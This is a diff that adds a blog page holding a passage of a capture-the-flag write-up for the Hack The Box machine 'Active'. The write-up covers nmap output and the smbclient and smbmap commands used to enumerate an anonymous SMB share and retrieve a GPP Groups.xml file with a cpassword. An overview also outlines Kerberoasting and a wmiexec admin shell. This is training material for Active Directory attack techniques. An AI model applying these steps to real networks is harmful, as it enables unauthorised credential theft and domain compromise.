@@ -1,0 +1,292 @@
+<!DOCTYPE html><html lang="en"><head><meta charset="UTF-8"><meta name="viewport" content="width=device-width, initial-scale=1"><link rel="icon" href="/favicon.ico"><meta name="description" content="Active is an easy to medium difficulty machine, which features two very prevalent techniques to gain privileges within an Active Directory environment."><title>Active | HunterSploit</title><meta name="referrer" content="strict-origin-when-cross-origin"><meta name="robots" content="noindex, nofollow"><link rel="canonical" href="https://dev.huntersploit.me/blog/active/"><meta property="og:type" content="website"><meta property="og:title" content="Active | HunterSploit"><meta property="og:description" content="Active is an easy to medium difficulty machine, which features two very prevalent techniques to gain privileges within an Active Directory environment."><meta property="og:url" content="https://dev.huntersploit.me/blog/active/"><script>
+      try {
+        if (localStorage.getItem('huntersploit-theme') === 'light') document.documentElement.dataset.theme = 'light';
+      } catch {}
+    </script><link rel="alternate" type="application/rss+xml" title="HunterSploit RSS" href="/rss.xml"><link rel="stylesheet" href="/_astro/BaseLayout.Cp2MtlUr.css"><link rel="stylesheet" href="/_astro/_slug_.CltjFnBE.css"><style>.page-head[data-astro-cid-coi6htuc]{margin-bottom:1.25rem}.achievement-group[data-astro-cid-coi6htuc]{margin-top:2rem}.achievement-group[data-astro-cid-coi6htuc] .editorial-list[data-astro-cid-coi6htuc]{max-width:54rem}.achievement-group[data-astro-cid-coi6htuc] .editorial-entry[data-astro-cid-coi6htuc]{padding-block:1.1rem}.achievement-group[data-astro-cid-coi6htuc] .editorial-entry[data-astro-cid-coi6htuc]:target{border-block-start-color:var(--accent)}.achievement-group[data-astro-cid-coi6htuc] h3[data-astro-cid-coi6htuc]{font-size:clamp(1.15rem,2vw,1.3rem);line-height:1.3}[data-astro-cid-coi6htuc][data-group=featured] h3[data-astro-cid-coi6htuc]{font-size:clamp(1.3rem,2.5vw,1.55rem)}.outcomes[data-astro-cid-coi6htuc]{font-variant-numeric:tabular-nums;flex-wrap:wrap;gap:.1rem 1rem;display:flex}.outcomes[data-astro-cid-coi6htuc] strong[data-astro-cid-coi6htuc]{font-weight:650}.achievement-description[data-astro-cid-coi6htuc]{max-width:65ch}.achievement-group[data-astro-cid-coi6htuc] .entry-links[data-astro-cid-coi6htuc]{margin-block-start:.55rem}.achievement-group[data-astro-cid-coi6htuc] .entry-links[data-astro-cid-coi6htuc] a[data-astro-cid-coi6htuc]{padding-block:.2rem;display:inline-block}.achievement-group[data-astro-cid-coi6htuc] img[data-astro-cid-coi6htuc]{object-fit:contain;max-height:20rem;margin-block:.75rem;display:block}.tags[data-astro-cid-coi6htuc] a[data-astro-cid-coi6htuc]{justify-content:center;align-items:center;min-width:44px;min-height:44px;display:inline-flex}.tags[data-astro-cid-coi6htuc] a[data-astro-cid-coi6htuc][aria-current=page]{color:var(--text);background:var(--surface-raised);border-color:currentColor;font-weight:650}
+.archive-entry[data-astro-cid-euwjqsyb]{--secondary:color-mix(in srgb, var(--muted) 75%, var(--text));border-top:1px solid var(--line);overflow-wrap:anywhere;grid-template-rows:auto auto auto auto auto;grid-template-columns:minmax(0,1fr);padding-block:clamp(1.65rem,3vw,2.6rem);display:grid}.archive-entry[data-astro-cid-euwjqsyb][hidden]{display:none}.archive-entry[data-astro-cid-euwjqsyb]:last-child{border-bottom:1px solid var(--line)}.illustrated[data-astro-cid-euwjqsyb]{grid-template-columns:minmax(0,1fr) clamp(12rem,22vw,17.5rem);column-gap:clamp(2rem,5vw,5rem)}.archive-entry[data-astro-cid-euwjqsyb]>[data-astro-cid-euwjqsyb]:not(img){grid-column:1}.archive-entry[data-astro-cid-euwjqsyb] img[data-astro-cid-euwjqsyb]{aspect-ratio:3/2;object-fit:contain;border-radius:.45rem;grid-area:1/2/6/3;align-self:center;width:100%;height:auto}.archive-date[data-astro-cid-euwjqsyb],.archive-meta[data-astro-cid-euwjqsyb],.machine[data-astro-cid-euwjqsyb],ul[data-astro-cid-euwjqsyb]{flex-wrap:wrap;align-items:center;display:flex}.archive-date[data-astro-cid-euwjqsyb]{color:var(--muted);font-variant-numeric:tabular-nums;gap:.3rem 1.1rem;font-size:.875rem}span[data-astro-cid-euwjqsyb]{align-items:center;gap:.38rem;min-width:0;display:inline-flex}span[data-astro-cid-euwjqsyb] svg{flex:none;width:1.05em;height:1.05em}i[data-astro-cid-euwjqsyb]{fill:currentColor;display:inline-flex}h2[data-astro-cid-euwjqsyb]{text-wrap:pretty;margin:.42rem 0 .52rem;font-size:clamp(1.5rem,2.4vw,2rem);line-height:1.22}a[data-astro-cid-euwjqsyb]{text-decoration:none}h2[data-astro-cid-euwjqsyb] a[data-astro-cid-euwjqsyb]{color:var(--text)}a[data-astro-cid-euwjqsyb]:is(:hover,:focus-visible){color:var(--accent);text-decoration:underline .07em}.archive-meta[data-astro-cid-euwjqsyb]{color:var(--secondary);gap:.3rem 0;font-size:.9rem}.archive-meta[data-astro-cid-euwjqsyb]>[data-astro-cid-euwjqsyb]{line-height:1.45}.machine[data-astro-cid-euwjqsyb]{gap:.4rem 0;max-width:100%}.machine[data-astro-cid-euwjqsyb] span[data-astro-cid-euwjqsyb]{border-left:1px solid var(--line);margin-left:.85rem;padding-left:.85rem}.archive-meta[data-astro-cid-euwjqsyb] a[data-astro-cid-euwjqsyb]{font-weight:550}.difficulty[data-astro-cid-euwjqsyb][data-level=easy]{color:#72cfa1}.difficulty[data-astro-cid-euwjqsyb]:is([data-level=medium],[data-level=intermediate]){color:var(--warning)}.difficulty[data-astro-cid-euwjqsyb]:is([data-level=hard],[data-level=insane]){color:var(--danger)}:root[data-theme=light] .difficulty[data-astro-cid-euwjqsyb][data-level=easy]{color:#176a46}p[data-astro-cid-euwjqsyb]{max-width:76ch;color:color-mix(in srgb, var(--text) 84%, var(--muted));margin:.95rem 0 0;font-size:1rem;line-height:1.72}ul[data-astro-cid-euwjqsyb]{gap:.25rem .95rem;margin:.8rem 0 0;padding:0;list-style:none}li[data-astro-cid-euwjqsyb]{min-width:0}li[data-astro-cid-euwjqsyb] a[data-astro-cid-euwjqsyb]{color:var(--secondary);font-size:.875rem;line-height:1.8;display:inline-block}li[data-astro-cid-euwjqsyb] a[data-astro-cid-euwjqsyb]:before{content:"#";color:var(--accent);margin-right:.08em}@media (width<=54rem){.machine[data-astro-cid-euwjqsyb]{flex-basis:100%}.machine[data-astro-cid-euwjqsyb] span[data-astro-cid-euwjqsyb]:first-child{border:none;margin-left:0;padding-left:0}.archive-meta[data-astro-cid-euwjqsyb]{row-gap:.45rem}}@media (width<=43rem){.illustrated[data-astro-cid-euwjqsyb]{grid-template-columns:minmax(0,1fr) clamp(5rem,23vw,8rem);gap:0 1rem}.archive-entry[data-astro-cid-euwjqsyb] img[data-astro-cid-euwjqsyb]{grid-area:1/2/3/3}.archive-entry[data-astro-cid-euwjqsyb]>[data-astro-cid-euwjqsyb]:is(.archive-meta,p,ul){grid-column:1/-1}.archive-date[data-astro-cid-euwjqsyb]{gap:.15rem .65rem;font-size:.81rem}.archive-meta[data-astro-cid-euwjqsyb]{row-gap:.55rem;margin-top:.3rem;font-size:.84rem}.machine[data-astro-cid-euwjqsyb] span[data-astro-cid-euwjqsyb]+span[data-astro-cid-euwjqsyb]{margin-left:.6rem;padding-left:.6rem}p[data-astro-cid-euwjqsyb]{font-size:.97rem}li[data-astro-cid-euwjqsyb] a[data-astro-cid-euwjqsyb]{line-height:2.15}}
+.page-head[data-astro-cid-x255k2k2]{margin-bottom:1.5rem}.archive[data-astro-cid-x255k2k2]{position:relative}.archive[data-astro-cid-x255k2k2]:has(.article-filters) .page-head[data-astro-cid-x255k2k2]{max-width:calc(100% - 12rem);margin-bottom:2rem}.article-filters[data-astro-cid-x255k2k2] summary[data-astro-cid-x255k2k2]{background:var(--surface);border:1px solid var(--line);border-radius:.4rem;align-items:center;gap:.6rem;min-height:44px;padding:.5rem .9rem;font-size:.92rem;list-style:none;display:flex;position:absolute;top:.2rem;right:0}summary[data-astro-cid-x255k2k2]::-webkit-details-marker{display:none}summary[data-astro-cid-x255k2k2] svg{width:1rem;height:1rem}summary[data-astro-cid-x255k2k2]:hover,details[data-astro-cid-x255k2k2][open] summary[data-astro-cid-x255k2k2]{color:var(--accent)}.article-filters[data-astro-cid-x255k2k2] .filters[data-astro-cid-x255k2k2]{grid-template-columns:2fr 1fr 1fr;gap:1rem;display:grid}.article-filters[data-astro-cid-x255k2k2] label[data-astro-cid-x255k2k2]{gap:.25rem;min-width:0;font-size:.9rem;display:grid}.article-filters[data-astro-cid-x255k2k2] [data-astro-cid-x255k2k2]:is(input,select){width:100%;min-width:0}.filter-feedback[data-astro-cid-x255k2k2]{align-items:center;gap:1rem;min-height:3.5rem;display:flex}.filter-feedback[data-astro-cid-x255k2k2] p[data-astro-cid-x255k2k2]{margin:0}.filter-feedback[data-astro-cid-x255k2k2] button[data-astro-cid-x255k2k2]{color:var(--accent);background:0 0;border:0;padding:.55rem 0;font-size:.9rem}@media (width<=48rem){.archive[data-astro-cid-x255k2k2]:has(.article-filters) .page-head[data-astro-cid-x255k2k2]{max-width:none;margin-bottom:1.45rem}.archive[data-astro-cid-x255k2k2]:has(.article-filters) h1[data-astro-cid-x255k2k2]{padding-inline-end:10rem}.article-filters[data-astro-cid-x255k2k2] summary[data-astro-cid-x255k2k2]{top:0}.article-filters[data-astro-cid-x255k2k2] .filters[data-astro-cid-x255k2k2]{grid-template-columns:minmax(0,1fr) minmax(0,1fr)}.article-filters[data-astro-cid-x255k2k2] label[data-astro-cid-x255k2k2]:first-child{grid-column:1/-1}}@media (width<=32rem){.article-filters[data-astro-cid-x255k2k2] .filters[data-astro-cid-x255k2k2]{grid-template-columns:minmax(0,1fr)}}.article-filters[data-astro-cid-x255k2k2] input[data-astro-cid-x255k2k2],.article-filters[data-astro-cid-x255k2k2] select[data-astro-cid-x255k2k2]{min-height:44px}.archive-search[data-astro-cid-x255k2k2],.series-links[data-astro-cid-x255k2k2]{margin-block-start:1rem}
+.research[data-astro-cid-omha2cvd] .page-head[data-astro-cid-omha2cvd]{margin-bottom:1.3rem}.demo[data-astro-cid-omha2cvd]{max-width:48rem;margin-bottom:1rem}.archive-tools[data-astro-cid-omha2cvd]{gap:.55rem;max-width:36rem;display:grid}.archive-tools[data-astro-cid-omha2cvd] input[data-astro-cid-omha2cvd]{width:100%}.filter-group[data-astro-cid-omha2cvd]{flex-wrap:wrap;gap:.35rem;display:flex}.filter-group[data-astro-cid-omha2cvd] button[data-astro-cid-omha2cvd]{min-width:44px;min-height:44px;padding:.3rem .65rem}.filter-group[data-astro-cid-omha2cvd] button[data-astro-cid-omha2cvd][aria-pressed=true]{color:var(--accent);border-color:var(--accent)}.sr-only[data-astro-cid-omha2cvd]{clip-path:inset(50%);white-space:nowrap;width:1px;height:1px;position:absolute;overflow:hidden}.archive-status[data-astro-cid-omha2cvd]{margin:.65rem 0 1.15rem}.year[data-astro-cid-omha2cvd]+.year[data-astro-cid-omha2cvd]{margin-top:1.75rem}.research[data-astro-cid-omha2cvd] .editorial-list[data-astro-cid-omha2cvd]{max-width:54rem}.disclosure[data-astro-cid-omha2cvd]{padding-block:1.1rem}.disclosure[data-astro-cid-omha2cvd]:has(h3:target){border-block-start-color:var(--accent)}.disclosure[data-astro-cid-omha2cvd] h3[data-astro-cid-omha2cvd]{scroll-margin-block-start:1rem;font-size:clamp(1.15rem,2vw,1.3rem);line-height:1.3}.record-summary[data-astro-cid-omha2cvd],.record-meta[data-astro-cid-omha2cvd],.record-rating[data-astro-cid-omha2cvd]{flex-wrap:wrap;align-items:baseline;gap:.15rem .8rem;display:flex}.record-summary[data-astro-cid-omha2cvd],.record-rating[data-astro-cid-omha2cvd]{font-size:.9rem}.record-rating[data-astro-cid-omha2cvd],.alias[data-astro-cid-omha2cvd]{color:var(--muted)}.official-record[data-astro-cid-omha2cvd]{font-weight:650}.severity[data-astro-cid-omha2cvd]{text-transform:capitalize}.severity[data-astro-cid-omha2cvd][data-severity=critical],.severity[data-astro-cid-omha2cvd][data-severity=high]{color:var(--danger)}.severity[data-astro-cid-omha2cvd][data-severity=medium]{color:var(--warning)}.record-links[data-astro-cid-omha2cvd]{margin:.55rem 0 0;padding:0;list-style:none}.record-links[data-astro-cid-omha2cvd] a[data-astro-cid-omha2cvd],.official-record[data-astro-cid-omha2cvd]{padding-block:.2rem;display:inline-block}@media (pointer:coarse){.record-links[data-astro-cid-omha2cvd] a[data-astro-cid-omha2cvd],.official-record[data-astro-cid-omha2cvd]{align-items:center;min-block-size:32px;display:inline-flex}}
+.profile[data-astro-cid-47c7ycy6]{background:var(--bg);border:1px solid var(--line);font:1rem/normal var(--sans);border-radius:10px;padding:clamp(24px,4vw,38px)}.avatar[data-astro-cid-47c7ycy6]{background:var(--surface);border-radius:14px;width:140px;height:140px;margin-inline:auto;display:block}:root:not([data-theme=light]) .profile[data-astro-cid-47c7ycy6]{--profile-link:#c9d1d9;color:#f0f6fc;box-shadow:0 16px 36px #00000073}.intro[data-astro-cid-47c7ycy6]{margin-top:18px}.role[data-astro-cid-47c7ycy6]{color:var(--muted);letter-spacing:.08em;text-transform:uppercase;margin:0;font-size:.85rem}h1[data-astro-cid-47c7ycy6]{letter-spacing:normal;margin:10px 0;font-size:clamp(1.9rem,5vw,3.1rem);font-weight:800;line-height:normal}.tagline[data-astro-cid-47c7ycy6]{color:var(--profile-link,var(--text));margin:0;font-size:clamp(1rem,2vw,1.22rem);line-height:1.55}.bio[data-astro-cid-47c7ycy6]{color:var(--muted);max-width:66ch;margin:18px 0 0;line-height:1.7}.socials[data-astro-cid-47c7ycy6]{flex-wrap:wrap;gap:10px;margin-top:22px;display:flex}.socials[data-astro-cid-47c7ycy6] a[data-astro-cid-47c7ycy6]{border:1px solid var(--line);background:var(--surface);color:var(--profile-link,var(--text));border-radius:6px;align-items:center;gap:.4rem;padding:8px 10px;font-size:.92rem;text-decoration:none;display:inline-flex}.socials[data-astro-cid-47c7ycy6] a[data-astro-cid-47c7ycy6]:hover{background:var(--surface-raised)}.social-icon[data-astro-cid-47c7ycy6]{display:inline-flex}.social-icon[data-astro-cid-47c7ycy6] svg{fill:currentColor;width:1rem;height:1rem}@media (width<=50rem){.socials[data-astro-cid-47c7ycy6] a[data-astro-cid-47c7ycy6]{min-height:44px}}.home-layout[data-astro-cid-lcdefpme]{max-width:860px;margin-inline:auto;display:grid}.home-intro[data-astro-cid-lcdefpme]+section[data-astro-cid-lcdefpme]{margin-block-start:clamp(1rem,2.5vw,2rem)}.home-layout[data-astro-cid-lcdefpme]>section[data-astro-cid-lcdefpme]+section[data-astro-cid-lcdefpme]{margin-block-start:clamp(2rem,5vw,3.5rem)}.work-list[data-astro-cid-lcdefpme],.support-list[data-astro-cid-lcdefpme]{margin:0 0 1rem;padding:0;list-style:none}.work-list[data-astro-cid-lcdefpme] li[data-astro-cid-lcdefpme]{border-block-start:1px solid var(--line);grid-template-columns:minmax(0,1fr) auto;gap:.25rem 1rem;padding-block:.8rem;display:grid}.work-list[data-astro-cid-lcdefpme] h3[data-astro-cid-lcdefpme]{margin:0;font-size:1.1rem}.work-list[data-astro-cid-lcdefpme] p[data-astro-cid-lcdefpme]{grid-column:1/-1}.work-list[data-astro-cid-lcdefpme] time[data-astro-cid-lcdefpme]{color:var(--muted);font-size:.875rem}.preview-meta[data-astro-cid-lcdefpme]{flex-wrap:wrap;align-items:baseline;gap:.1rem .7rem;font-size:.875rem;display:flex}.research-preview[data-astro-cid-lcdefpme] .work-list[data-astro-cid-lcdefpme] h3[data-astro-cid-lcdefpme]{line-height:1.35}.support-list[data-astro-cid-lcdefpme]{gap:.65rem;display:grid}@media (width<=38rem){.work-list[data-astro-cid-lcdefpme] li[data-astro-cid-lcdefpme]{grid-template-columns:minmax(0,1fr)}}@media (prefers-reduced-motion:no-preference){.home-intro[data-astro-cid-lcdefpme]:not(:focus-within){--arrival-opacity:.48;--arrival-distance:12px;animation:.5s cubic-bezier(.22,1,.36,1) home-arrival}.home-layout[data-astro-cid-lcdefpme]>section[data-astro-cid-lcdefpme].reveal-pending:not(:focus-within):not(:target){opacity:0}.home-layout[data-astro-cid-lcdefpme]>section[data-astro-cid-lcdefpme].arriving:not(:focus-within):not(:target){--arrival-opacity:0;--arrival-distance:10px;animation:.38s cubic-bezier(.22,1,.36,1) home-arrival}@keyframes home-arrival{0%{opacity:var(--arrival-opacity);transform:translateY(var(--arrival-distance))}to{opacity:1;transform:none}}}
+.page-head[data-astro-cid-wp2l4cmv]{margin-block-end:1.5rem}form[data-astro-cid-wp2l4cmv]{gap:.4rem;display:grid}label[data-astro-cid-wp2l4cmv]{font-weight:600}input[data-astro-cid-wp2l4cmv]{width:100%;min-height:44px}#search-status[data-astro-cid-wp2l4cmv]{color:var(--muted);margin:.75rem 0}ol[data-astro-cid-wp2l4cmv]{margin:0 0 1rem;padding:0;list-style:none}ol[data-astro-cid-wp2l4cmv] .search-description{color:var(--muted)}
+</style><script type="module" src="/_astro/page.Dc1RmEYw.js"></script></head><body><a class="skip" href="#main">Skip to content</a><header class="site-header"><div class="wrap header-inner"><a class="wordmark" href="/"><img src="/_astro/profile-placeholder.B0Zp8fK6_Z2rCHgn.webp" srcset="/_astro/profile-placeholder.B0Zp8fK6_Z2rCHgn.webp 1x, /_astro/profile-placeholder.B0Zp8fK6_ZkJehJ.webp 2x" alt loading="eager" decoding="async" width="29" height="29" class="wordmark-avatar"> HunterSploit</a><nav class="desktop-nav" aria-label="Primary"><a href="/" data-astro-prefetch="hover">Home</a><a href="/blog/" data-astro-prefetch="hover" aria-current="page">Blog</a><a href="/research/" data-astro-prefetch="hover">Research</a><a href="/achievements/" data-astro-prefetch="hover">Achievements</a></nav><div class="header-actions"><a class="search-link" href="/search/" data-astro-prefetch="hover" aria-label="Search"><span aria-hidden="true"><!-- @license lucide-static v1.87.0 - ISC -->
+<svg
+  class="lucide lucide-search"
+  xmlns="http://www.w3.org/2000/svg"
+  width="24"
+  height="24"
+  viewBox="0 0 24 24"
+  fill="none"
+  stroke="currentColor"
+  stroke-width="2"
+  stroke-linecap="round"
+  stroke-linejoin="round"
+>
+  <path d="m21 21-4.34-4.34" />
+  <circle cx="11" cy="11" r="8" />
+</svg>
+</span></a><button type="button" class="theme-button" aria-label="Light theme" aria-pressed="false" hidden><span aria-hidden="true"><!-- @license lucide-static v1.87.0 - ISC -->
+<svg
+  class="lucide lucide-sun-moon"
+  xmlns="http://www.w3.org/2000/svg"
+  width="24"
+  height="24"
+  viewBox="0 0 24 24"
+  fill="none"
+  stroke="currentColor"
+  stroke-width="2"
+  stroke-linecap="round"
+  stroke-linejoin="round"
+>
+  <path d="M12 2v2" />
+  <path d="M14.837 16.385a6 6 0 1 1-7.223-7.222c.624-.147.97.66.715 1.248a4 4 0 0 0 5.26 5.259c.589-.255 1.396.09 1.248.715" />
+  <path d="M16 12a4 4 0 0 0-4-4" />
+  <path d="m19 5-1.256 1.256" />
+  <path d="M20 12h2" />
+</svg>
+</span></button><details class="mobile-nav"><summary aria-label="Menu"><span aria-hidden="true"><!-- @license lucide-static v1.87.0 - ISC -->
+<svg
+  class="lucide lucide-menu"
+  xmlns="http://www.w3.org/2000/svg"
+  width="24"
+  height="24"
+  viewBox="0 0 24 24"
+  fill="none"
+  stroke="currentColor"
+  stroke-width="2"
+  stroke-linecap="round"
+  stroke-linejoin="round"
+>
+  <path d="M4 5h16" />
+  <path d="M4 12h16" />
+  <path d="M4 19h16" />
+</svg>
+</span></summary><nav aria-label="Primary"><a href="/" data-astro-prefetch="hover">Home</a><a href="/blog/" data-astro-prefetch="hover" aria-current="page">Blog</a><a href="/research/" data-astro-prefetch="hover">Research</a><a href="/achievements/" data-astro-prefetch="hover">Achievements</a></nav></details></div></div></header><main id="main" class="wrap main" tabindex="-1"><p class="preview-notice">Public staging · Review version of HunterSploit.</p><div class="reader" id="article-top"><div class="article-trail"><nav aria-label="Breadcrumb"><a href="/">Home</a> / <a href="/blog/">Blog</a> /<a href="/blog/category/write-ups/">CTF and lab write-ups</a></nav></div><div class="article-grid with-contents"><article class="article" data-pagefind-body><header class="article-head" data-pagefind-filter="category:CTF and lab write-ups" data-pagefind-meta="category:CTF and lab write-ups"><h1 data-pagefind-meta="title">Active</h1><p class="lede" data-pagefind-meta="description">Active is an easy to medium difficulty machine, which features two very prevalent techniques to gain privileges within an Active Directory environment.</p><div class="article-meta"><span class="author">HunterSploit</span><time datetime="2026-12-26">Dec 26, 2026</time><span class="duration"><!-- @license lucide-static v1.87.0 - ISC -->
+<svg
+  class="lucide lucide-clock"
+  xmlns="http://www.w3.org/2000/svg"
+  width="24"
+  height="24"
+  viewBox="0 0 24 24"
+  fill="none"
+  stroke="currentColor"
+  stroke-width="2"
+  stroke-linecap="round"
+  stroke-linejoin="round"
+>
+  <circle cx="12" cy="12" r="10" />
+  <path d="M12 6v6l4 2" />
+</svg>
+5 min read</span><nav aria-label="Article tags"><a data-pagefind-filter="tag" href="/blog/tag/htb-labs/">htb-labs</a><a data-pagefind-filter="tag" href="/blog/tag/active-directory/">active-directory</a><a data-pagefind-filter="tag" href="/blog/tag/smb/">smb</a><a data-pagefind-filter="tag" href="/blog/tag/ldap/">ldap</a><a data-pagefind-filter="tag" href="/blog/tag/gpp-attack/">gpp-attack</a><a data-pagefind-filter="tag" href="/blog/tag/kerberoasting/">kerberoasting</a><a data-pagefind-filter="tag" href="/blog/tag/impacket/">impacket</a></nav></div><div class="machine-info"><dl><div><dt>Platform</dt><dd>Hack The Box Labs</dd></div><div><dt>OS</dt><dd>Windows</dd></div><div><dt>Difficulty</dt><dd>Easy</dd></div></dl><a href="https://app.hackthebox.com/machines/Active">Machine page<!-- @license lucide-static v1.87.0 - ISC -->
+<svg
+  class="lucide lucide-arrow-up-right"
+  xmlns="http://www.w3.org/2000/svg"
+  width="24"
+  height="24"
+  viewBox="0 0 24 24"
+  fill="none"
+  stroke="currentColor"
+  stroke-width="2"
+  stroke-linecap="round"
+  stroke-linejoin="round"
+>
+  <path d="M7 7h10v10" />
+  <path d="M7 17 17 7" />
+</svg>
+</a></div></header><details class="toc-mobile" data-pagefind-ignore><summary><!-- @license lucide-static v1.87.0 - ISC -->
+<svg
+  class="lucide lucide-list"
+  xmlns="http://www.w3.org/2000/svg"
+  width="24"
+  height="24"
+  viewBox="0 0 24 24"
+  fill="none"
+  stroke="currentColor"
+  stroke-width="2"
+  stroke-linecap="round"
+  stroke-linejoin="round"
+>
+  <path d="M3 5h.01" />
+  <path d="M3 12h.01" />
+  <path d="M3 19h.01" />
+  <path d="M8 5h13" />
+  <path d="M8 12h13" />
+  <path d="M8 19h13" />
+</svg>
+On this page</summary><nav aria-label="Article contents"><ul><li class="depth-2"><a href="#overview">Overview</a></li><li class="depth-2"><a href="#notes">Notes</a></li><li class="depth-2"><a href="#enumeration">Enumeration</a></li><li class="depth-4"><a href="#nmap-scan">Nmap Scan:</a></li><li class="depth-4"><a href="#smb-share-enumeration">SMB Share Enumeration</a></li><li class="depth-4"><a href="#group-policy-preferences">Group Policy Preferences</a></li><li class="depth-2"><a href="#initial-foothold">Initial Foothold</a></li><li class="depth-2"><a href="#privilege-escalation">Privilege Escalation</a></li><li class="depth-4"><a href="#enumerating-users">Enumerating Users</a></li><li class="depth-4"><a href="#kerberoasting">Kerberoasting</a></li><li class="depth-4"><a href="#getting-a-shell">Getting a Shell</a></li><li class="depth-2"><a href="#key-takeaways">Key Takeaways</a></li></ul></nav></details><div class="article-body"><h2 id="overview">Overview</h2>
+<p>Active is an easy Windows AD machine. Initial access comes from an anonymously readable Replication share containing a GPP Groups.xml file with an encrypted password, which decrypts to valid creds for the SVC_TGS account. Those creds give read access to the Users share, where user.txt sits on the SVC_TGS desktop. From there, the SVC_TGS account can be used to Kerberoast the Administrator account (which has an SPN set), crack the ticket offline for the Administrator password, and get an admin shell via wmiexec.</p>
+<h2 id="notes">Notes</h2>
+<h2 id="enumeration">Enumeration</h2>
+<p>started with an nmap scan against the target</p>
+<h4 id="nmap-scan">Nmap Scan:</h4>
+<pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span></span></span>
+<span class="line"><span>PORT      STATE SERVICE       REASON          VERSION</span></span>
+<span class="line"><span>53/tcp    open  domain        syn-ack ttl 127 Microsoft DNS 6.1.7601 (1DB15D39) (Windows Server 2008 R2 SP1)</span></span>
+<span class="line"><span>| dns-nsid: </span></span>
+<span class="line"><span>|_  bind.version: Microsoft DNS 6.1.7601 (1DB15D39)</span></span>
+<span class="line"><span>139/tcp   open  netbios-ssn?  syn-ack ttl 127</span></span>
+<span class="line"><span>389/tcp   open  ldap          syn-ack ttl 127 Microsoft Windows Active Directory LDAP (Domain: active.htb, Site: Default-First-Site-Name)</span></span>
+<span class="line"><span>445/tcp   open  microsoft-ds? syn-ack ttl 127</span></span>
+<span class="line"><span>464/tcp   open  kpasswd5?     syn-ack ttl 127</span></span>
+<span class="line"><span>593/tcp   open  ncacn_http    syn-ack ttl 127 Microsoft Windows RPC over HTTP 1.0</span></span>
+<span class="line"><span>636/tcp   open  tcpwrapped    syn-ack ttl 127</span></span>
+<span class="line"><span>3268/tcp  open  ldap          syn-ack ttl 127 Microsoft Windows Active Directory LDAP (Domain: active.htb, Site: Default-First-Site-Name)</span></span>
+<span class="line"><span>3269/tcp  open  tcpwrapped    syn-ack ttl 127</span></span>
+<span class="line"><span>5722/tcp  open  msdfsr?       syn-ack ttl 127</span></span>
+<span class="line"><span>9389/tcp  open  mc-nmf        syn-ack ttl 127 .NET Message Framing</span></span>
+<span class="line"><span>49152/tcp open  unknown       syn-ack ttl 127</span></span>
+<span class="line"><span>49154/tcp open  unknown       syn-ack ttl 127</span></span>
+<span class="line"><span>49157/tcp open  ncacn_http    syn-ack ttl 127 Microsoft Windows RPC over HTTP 1.0</span></span>
+<span class="line"><span>49158/tcp open  unknown       syn-ack ttl 127</span></span>
+<span class="line"><span>49171/tcp open  unknown       syn-ack ttl 127</span></span>
+<span class="line"><span>1 service unrecognized despite returning data. If you know the service/version, please submit the following fingerprint at https://nmap.org/cgi-bin/submit.cgi?new-service :</span></span>
+<span class="line"><span>SF-Port139-TCP:V=7.991%I=7%D=12/12%Time=6B1D692F%P=x86_64-pc-linux-gnu%r(G</span></span>
+<span class="line"><span>SF:etRequest,5,"\x83\0\0\x01\x8f");</span></span>
+<span class="line"><span>Service Info: Host: DC; OS: Windows; CPE: cpe:/o:microsoft:windows_server_2008:r2:sp1, cpe:/o:microsoft:windows</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>Host script results:</span></span>
+<span class="line"><span>| smb2-security-mode: </span></span>
+<span class="line"><span>|   2.1: </span></span>
+<span class="line"><span>|_    Message signing enabled and required</span></span>
+<span class="line"><span>| smb2-time: </span></span>
+<span class="line"><span>|   date: 2026-12-12T15:31:31</span></span>
+<span class="line"><span>|_  start_date: 2026-12-12T15:21:07</span></span>
+<span class="line"><span>| p2p-conficker: </span></span>
+<span class="line"><span>|   Checking for Conficker.C or higher...</span></span>
+<span class="line"><span>|   Check 1 (port 64083/tcp): CLEAN (Couldn't establish connection (ERROR))</span></span>
+<span class="line"><span>|   Check 2 (port 52429/tcp): CLEAN (Couldn't establish connection (ERROR))</span></span>
+<span class="line"><span>|   Check 3 (port 30554/udp): CLEAN (Couldn't receive bytes: TIMEOUT)</span></span>
+<span class="line"><span>|   Check 4 (port 39021/udp): CLEAN (Couldn't receive bytes: ERROR)</span></span>
+<span class="line"><span>|_  0/4 checks are positive: Host is CLEAN or ports are blocked</span></span>
+<span class="line"><span>|_clock-skew: -1m44s</span></span></code></pre>
+<p>The scan shows ports like 53 (DNS), 389/3268 (LDAP), 445 (SMB) and 464 (kerberos) open, which are normal for a domain controller.</p>
+<h4 id="smb-share-enumeration">SMB Share Enumeration</h4>
+<pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>smbclient -N -L \\\\10.129.79.36 </span></span></code></pre>
+<p>anonymous login worked and it listed the shares: ADMIN$, C$, IPC$, NETLOGON, Replication, SYSVOL, and Users.</p>
+<p><img loading="lazy" width="980" height="408" src="/media/articles/active/7d1a254c6d4e50d89ab4249b1eb08f15.png" alt=""></p>
+<p>was able to login into the replication share, browsing into it i found an active.htb folder with DfsrPrivate, Policies, and scripts subfolders.</p>
+<p><img loading="lazy" width="1173" height="888" src="/media/articles/active/036b57d7d57a1e20a31916b4685e0d3d.png" alt=""></p>
+<h4 id="group-policy-preferences">Group Policy Preferences</h4>
+<p>the <code>Policies</code> folder has a <code>Group Policy</code></p>
+<p>used smbmap to enumerate the full share:</p>
+<pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>smbmap -H 10.129.79.36 -r Replication --depth 10 </span></span></code></pre>
+<p>the output listed the full directory structure under Policies, that’s where i spotted a Groups.xml file.</p>
+<p><img loading="lazy" width="1571" height="850" src="/media/articles/active/49c7ff3778c53dc0e47cdebb7a3f2da7.png" alt=""></p>
+<p>was able to identify a Groups.xml file, downloading it:</p>
+<pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>smbmap -H 10.129.79.36 -r Replication --depth 10 -A Groups.xml -q</span></span></code></pre>
+<p>file downloaded fine.</p>
+<p><img loading="lazy" width="1906" height="703" src="/media/articles/active/dffb2c416cdc74968fee956fe212708a.png" alt=""></p>
+<p>reading the file we get encrypted password for <code>SVC_TGS</code>, the XML has a cpassword field along with the username.</p>
